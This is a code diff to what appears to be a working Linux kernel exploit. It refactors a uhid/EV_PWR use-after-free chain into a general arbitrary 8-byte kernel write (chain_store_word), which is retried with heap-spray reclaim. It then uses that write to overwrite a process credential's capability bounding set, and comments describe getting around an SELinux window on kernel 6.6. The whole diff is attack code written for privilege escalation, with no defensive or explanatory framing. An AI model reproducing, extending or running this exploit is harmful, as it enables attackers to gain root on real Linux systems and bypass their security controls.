@@ -674,7 +674,8 @@ static void ch_put64(unsigned char *p, unsigned long long v)
  */
 static void build_chain_payload(unsigned char *b, unsigned long long base,
                                 unsigned long long slide,
-                                unsigned long long target)
+                                unsigned long long target,
+                                unsigned int code, unsigned int value)
 {
     unsigned long long data = base + UHID_INPUT_DATA;
     unsigned long long p = data + CHAIN_P_OFF;
@@ -703,11 +704,12 @@ static void build_chain_payload(unsigned char *b, unsigned long long base,
     ch_put64(b + CHAIN_D_OFF + IDEV_VALS, target);
     b[CHAIN_D_OFF + IDEV_INHIBITED] = 0;
 
-    /* Pre-filled {EV_PWR, 0xffff, 0x01ffffff}.  At cap_bset-2 this is
+    /* Pre-filled {EV_PWR, code, value}.  The bset caller uses
+     * {0x16, 0xffff, 0x01ffffff}: at cap_bset-2 this is
      * ff ff ff ff ff 01 over bset[0..5], i.e. 0x01ffffffffff. */
     ch_put16(b + CHAIN_E_OFF, EV_PWR);
-    ch_put16(b + CHAIN_E_OFF + 2, 0xffff);
-    ch_put32(b + CHAIN_E_OFF + 4, 0x01ffffff);
+    ch_put16(b + CHAIN_E_OFF + 2, code);
+    ch_put32(b + CHAIN_E_OFF + 4, value);
 }
 
 static int uhid_input2_raw(int fd, const unsigned char *data, size_t n)
@@ -776,46 +778,70 @@ int chain_anchor_create(int *fd_out, unsigned long long *base_out)
 }
 
 int chain_fill_anchor(int fd, unsigned long long base,
-                      unsigned long long slide, unsigned long long target)
+                      unsigned long long slide, unsigned long long target,
+                      unsigned int code, unsigned int value)
 {
     unsigned char *b = malloc(4096);
     int rc;
 
     if (!b)
         return -1;
-    build_chain_payload(b, base, slide, target);
+    build_chain_payload(b, base, slide, target, code, value);
     rc = uhid_input2_raw(fd, b, 4096);
     free(b);
     usleep(10000);
     return rc;
 }
 
+/*
+ * One oracle-gated arbitrary 8-byte store through the EV_PWR chain.
+ *
+ * The chain's input_value is {EV_PWR, code, value}; EV_PWR has no code or
+ * value validation in input_handle_event(), so `code` is fully controlled.
+ * This is what the 6.6 SELinux window needs: the switch primitive cannot
+ * produce an odd byte at initialized.
+ */
+int chain_store_word(unsigned long long target, unsigned int code,
+                     unsigned int value, unsigned long long slide, int spray)
+{
+    for (int attempt = 1; attempt <= STORE_ATTEMPTS; attempt++) {
+        int anchor_fd = -1;
+        unsigned long long base = 0;
+        unsigned long long dev;
+
+        if (chain_anchor_create(&anchor_fd, &base) != 0)
+            goto miss;
+        if (chain_fill_anchor(anchor_fd, base, slide, target, code, value) != 0) {
+            wlog("[!] chain: cannot fill anchor\n");
+            goto miss;
+        }
+        dev = uaf_arm_ex(0, 0, spray, base);
+        if (!dev) {
+            wlog("[!] chain: reclaim not confirmed; word not fired\n");
+            goto miss;
+        }
+        if (uaf_fire() != 0) {
+            wlog("[!] chain: pad report failed errno=%d\n", errno);
+            uaf_disarm();
+            goto miss;
+        }
+        uaf_disarm();
+        close(anchor_fd);
+        return 0;
+
+    miss:
+        if (anchor_fd >= 0)
+            close(anchor_fd);
+        if (attempt < STORE_ATTEMPTS)
+            wlog("[*] chain: store miss %d/%d, retrying\n",
+                 attempt, STORE_ATTEMPTS);
+    }
+    wlog("[!] chain: store failed after %d attempts\n", STORE_ATTEMPTS);
+    return -1;
+}
+
 int chain_set_bset(unsigned long long cred, unsigned long long slide, int spray)
 {
-    int anchor_fd = -1;
-    unsigned long long base = 0;
-    unsigned long long dev;
-    int rc = -1;
-
-    if (chain_anchor_create(&anchor_fd, &base) != 0)
-        return -1;
-    if (chain_fill_anchor(anchor_fd, base, slide, cred + CRED_CAP_BSET - 2) != 0) {
-        wlog("[!] chain: cannot fill anchor\n");
-        goto out;
-    }
-    dev = uaf_arm_ex(0, 0, spray, base);
-    if (!dev) {
-        wlog("[!] chain: reclaim not confirmed; bset not fired\n");
-        goto out;
-    }
-    if (uaf_fire() != 0) {
-        wlog("[!] chain: pad report failed errno=%d\n", errno);
-        uaf_disarm();
-        goto out;
-    }
-    uaf_disarm();
-    rc = 0;
-out:
-    close(anchor_fd);
-    return rc;
+    return chain_store_word(cred + CRED_CAP_BSET - 2, 0xffff, 0x01ffffff,
+                            slide, spray);
 }
